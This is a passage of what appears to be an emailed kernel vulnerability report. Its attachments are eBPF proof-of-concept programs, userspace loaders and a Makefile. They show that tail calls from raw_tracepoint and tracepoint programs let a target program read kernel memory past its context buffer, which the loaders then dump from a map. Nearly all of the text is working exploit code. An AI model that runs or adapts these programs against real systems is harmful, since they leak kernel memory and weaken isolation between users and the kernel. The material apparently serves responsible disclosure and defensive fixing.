+#include <bpf/libbpf.h>
+
+int main(int argc, char **argv)
+{
+	const char *path = argc > 1 ? argv[1] : "rawtp_chain_leak.bpf.o";
+	unsigned char ctx[8] = { 1, 2, 3, 4, 5, 6, 7, 8 };
+	struct bpf_object *obj;
+	int map_fd, cfd, tfd, k;
+
+	obj = bpf_object__open_file(path, NULL);
+	if (libbpf_get_error(obj) || bpf_object__load(obj))
+		return perror("load"), 1;
+
+	map_fd = bpf_map__fd(bpf_object__find_map_by_name(obj, "jmp_table"));
+	cfd = bpf_program__fd(bpf_object__find_program_by_name(obj, "caller"));
+	k = 0; tfd = bpf_program__fd(bpf_object__find_program_by_name(obj, "mid"));
+	bpf_map_update_elem(map_fd, &k, &tfd, BPF_ANY);
+	k = 1; tfd = bpf_program__fd(bpf_object__find_program_by_name(obj, "target"));
+	bpf_map_update_elem(map_fd, &k, &tfd, BPF_ANY);
+
+	LIBBPF_OPTS(bpf_test_run_opts, o, .ctx_in = ctx, .ctx_size_in = sizeof(ctx));
+	printf("target direct: %s\n",
+	       bpf_prog_test_run_opts(tfd, &o) ? strerror(errno) : "accepted");
+	printf("via chain:     %s\n",
+	       bpf_prog_test_run_opts(cfd, &o) ? strerror(errno) : "accepted");
+	return 0;
+}
+
+--PD/GQNepS9SeH0VD
+Content-Type: text/x-csrc; charset=us-ascii
+Content-Disposition: attachment; filename="rawtp_attach_leak.bpf.c"
+
+// SPDX-License-Identifier: GPL-2.0
+/* Modified for verification: target exfiltrates the 96 bytes it reads via `out`.
+ * sched_switch raw_tp has 3 args = 24 bytes; indices >= 3 are OOB.
+ */
+#include <linux/bpf.h>
+#include <bpf/bpf_helpers.h>
+
+struct {
+	__uint(type, BPF_MAP_TYPE_PROG_ARRAY);
+	__uint(max_entries, 1);
+	__type(key, __u32);
+	__type(value, __u32);
+} jmp_table SEC(".maps");
+
+struct {
+	__uint(type, BPF_MAP_TYPE_ARRAY);
+	__uint(max_entries, 12);
+	__type(key, __u32);
+	__type(value, __u64);
+} out SEC(".maps");
+
+__u64 sink;
+
+SEC("raw_tracepoint/sched_switch")
+int caller(void *ctx)			/* max_ctx_offset = 0 */
+{
+	bpf_tail_call(ctx, &jmp_table, 0);
+	return 0;
+}
+
+SEC("raw_tracepoint/sched_switch")
+int target(void *ctx)			/* max_ctx_offset = 96; sched_switch has 3 args */
+{
+	__u64 *a = ctx;
+
+#pragma clang loop unroll(full)
+	for (int i = 0; i < 12; i++) {
+		__u32 k = i;
+		__u64 v = a[i];
+		sink += v;
+		bpf_map_update_elem(&out, &k, &v, BPF_ANY);
+	}
+	return 0;
+}
+
+char LICENSE[] SEC("license") = "GPL";
+
+--PD/GQNepS9SeH0VD
+Content-Type: text/x-csrc; charset=us-ascii
+Content-Disposition: attachment; filename="rawtp_attach_leak.c"
+
+// SPDX-License-Identifier: GPL-2.0
+/* Modified for verification: dumps the exfiltrated words; indices >= 3 (byte >= 24) are OOB. */
+#include <errno.h>
+#include <stdio.h>
+#include <string.h>
+#include <unistd.h>
+#include <bpf/bpf.h>
+#include <bpf/libbpf.h>
+
+int main(int argc, char **argv)
+{
+	const char *path = argc > 1 ? argv[1] : "rawtp_attach_leak.bpf.o";
+	struct bpf_program *caller, *target;
+	struct bpf_object *obj;
+	int map_fd, out_fd, tfd, key = 0;
+
+	obj = bpf_object__open_file(path, NULL);
+	if (libbpf_get_error(obj) || bpf_object__load(obj))
+		return perror("load"), 1;
+
+	caller = bpf_object__find_program_by_name(obj, "caller");
+	target = bpf_object__find_program_by_name(obj, "target");
+	map_fd = bpf_map__fd(bpf_object__find_map_by_name(obj, "jmp_table"));
+	out_fd = bpf_map__fd(bpf_object__find_map_by_name(obj, "out"));
+	tfd = bpf_program__fd(target);
+
+	printf("target direct attach: %s\n",
+	       bpf_program__attach_raw_tracepoint(target, "sched_switch") ?
+	       "ACCEPTED" : strerror(errno));
+
+	bpf_map_update_elem(map_fd, &key, &tfd, BPF_ANY);
+	if (!bpf_program__attach_raw_tracepoint(caller, "sched_switch"))
+		return perror("attach caller"), 1;
+	printf("caller attach: ACCEPTED\n");
+	usleep(100000);
+
+	for (int i = 0; i < 12; i++) {
+		unsigned long long v = 0;
+		bpf_map_lookup_elem(out_fd, &i, &v);
+		printf("  [%2d] off=%3d 0x%016llx%s\n", i, i * 8, v,
+		       i >= 3 ? "  <- OOB (past 24-byte arg buffer)" : "");
+	}
+	return 0;
+}
+
+--PD/GQNepS9SeH0VD
+Content-Type: text/x-csrc; charset=us-ascii
+Content-Disposition: attachment; filename="tp_attach_bypass.bpf.c"
+
+// SPDX-License-Identifier: GPL-2.0
+/* Modified for verification: target exfiltrates the 248 bytes it reads via `out`.
+ * sys_enter_nanosleep tp buffer: 8B common + 8B nr + 2 args = 32 bytes;
+ * indices >= 4 (byte offset >= 32) are OOB.
+ */
+#include <linux/bpf.h>
+#include <bpf/bpf_helpers.h>
+
+struct {
+	__uint(type, BPF_MAP_TYPE_PROG_ARRAY);
+	__uint(max_entries, 1);
+	__type(key, __u32);
+	__type(value, __u32);
+} jmp_table SEC(".maps");
+
+struct {
+	__uint(type, BPF_MAP_TYPE_ARRAY);
+	__uint(max_entries, 32);
+	__type(key, __u32);
+	__type(value, __u64);
+} out SEC(".maps");
+
+__u64 sink;
+
+SEC("tracepoint/syscalls/sys_enter_nanosleep")
+int caller(void *ctx)			/* max_ctx_offset = 0 */
+{
+	bpf_tail_call(ctx, &jmp_table, 0);
+	return 0;
+}
+
+SEC("tracepoint/syscalls/sys_enter_nanosleep")
+int target(void *ctx)			/* max_ctx_offset = 256 */
+{
+	__u64 *a = ctx;
+
+#pragma clang loop unroll(full)
+	for (int i = 1; i < 100; i++) {
+		__u64 v = a[i];
+		sink += v;
+		if (i < 32) {
+			__u32 k = i;
+			bpf_map_update_elem(&out, &k, &v, BPF_ANY);
+		}
+	}
+	return 0;
+}
+
+char LICENSE[] SEC("license") = "GPL";
+
+--PD/GQNepS9SeH0VD
+Content-Type: text/x-csrc; charset=us-ascii
+Content-Disposition: attachment; filename="tp_attach_bypass.c"
+
+// SPDX-License-Identifier: GPL-2.0
+/* Modified for verification: dumps the exfiltrated words; indices >= 4 (byte >= 32) are OOB. */
+#include <errno.h>
+#include <stdio.h>
+#include <time.h>
+#include <sys/syscall.h>
+#include <string.h>
+#include <unistd.h>
+#include <bpf/bpf.h>
+#include <bpf/libbpf.h>
+
+int main(int argc, char **argv)
+{
+	const char *path = argc > 1 ? argv[1] : "tp_attach_bypass.bpf.o";
+	struct bpf_program *caller, *target;
+	struct bpf_object *obj;
+	int map_fd, out_fd, tfd, key = 0;
+
+	obj = bpf_object__open_file(path, NULL);
+	if (libbpf_get_error(obj) || bpf_object__load(obj))
+		return perror("load"), 1;
+
+	caller = bpf_object__find_program_by_name(obj, "caller");
+	target = bpf_object__find_program_by_name(obj, "target");
+	map_fd = bpf_map__fd(bpf_object__find_map_by_name(obj, "jmp_table"));
+	out_fd = bpf_map__fd(bpf_object__find_map_by_name(obj, "out"));
+	tfd = bpf_program__fd(target);
+
+	printf("target direct attach: %s\n",
+	       bpf_program__attach_tracepoint(target, "syscalls", "sys_enter_nanosleep") ?
+	       "ACCEPTED" : strerror(errno));
+
+	bpf_map_update_elem(map_fd, &key, &tfd, BPF_ANY);
+	if (!bpf_program__attach_tracepoint(caller, "syscalls", "sys_enter_nanosleep"))
+		return perror("attach caller"), 1;
+	printf("caller attach: ACCEPTED\n");
+
+	struct timespec ts = { .tv_sec = 0, .tv_nsec = 1000 * 1000 };
+	syscall(SYS_nanosleep, &ts, NULL); /* glibc nanosleep() uses clock_nanosleep; we want nr 35 */
+
+	for (int i = 1; i < 32; i++) {
+		unsigned long long v = 0;
+		bpf_map_lookup_elem(out_fd, &i, &v);
+		printf("  [%2d] off=%3d 0x%016llx%s\n", i, i * 8, v,
+		       i >= 4 ? "  <- OOB (past 32-byte tp buffer)" : "");
+	}
+	return 0;
+}
+
+--PD/GQNepS9SeH0VD
+Content-Type: text/plain; charset=us-ascii
+Content-Disposition: attachment; filename=Makefile
+
+PROGS := rawtp_chain_leak rawtp_attach_leak tp_attach_bypass
+
+all: $(PROGS) $(addsuffix .bpf.o,$(PROGS))
+
+%.bpf.o: %.bpf.c
+	clang -O2 -g -target bpf -c $< -o $@
+%: %.c
+	$(CC) -O2 -o $@ $< -lbpf -lelf -lz -lzstd
+clean:
+	rm -f $(PROGS) $(addsuffix .bpf.o,$(PROGS))
+.PHONY: all clean
+
+--PD/GQNepS9SeH0VD--
